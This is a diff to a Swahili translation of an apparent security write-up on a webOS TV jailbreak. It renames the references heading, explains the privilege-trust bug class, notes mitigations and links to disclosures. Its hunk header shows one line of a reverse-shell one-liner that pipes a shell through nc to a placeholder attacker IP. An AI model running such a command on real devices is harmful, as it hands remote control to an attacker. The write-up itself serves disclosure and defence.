@@ -70,7 +70,7 @@ cat /tmp/f | /bin/sh -i 2>&1 | nc <ATTACKER-IP> 23231 > /tmp/f
 - Aina hii ya bugs hutokea kutokana na kuamini values zinazotokana na client state isiyo na privileged access (TIDs) na kuziunganisha na signal handlers au logic yenye privileged access.<sup>[[1]](#references)</sup>
 - Imarisha usalama kwa kutekeleza credentials kwenye socket, kuthibitisha message formats, na kutenganisha privileged operations na thread identifiers zinazotolewa externally.
 
-## References
+## <span class="translation-source-anchor" id="references"></span>Marejeleo
 
 - [1] [Jailbreak webOS kwa ajili ya burudani (kwa ajili ya burudani tu)](https://ut.buglloc.com/2025/01/webos-jailbreak/)
 - [2] [LG WebOS Path Traversal, Authentication Bypass na Full Device Takeover (SSD Disclosure)](https://ssd-disclosure.com/lg-webos-tv-path-traversal-authentication-bypass-and-full-device-takeover/)
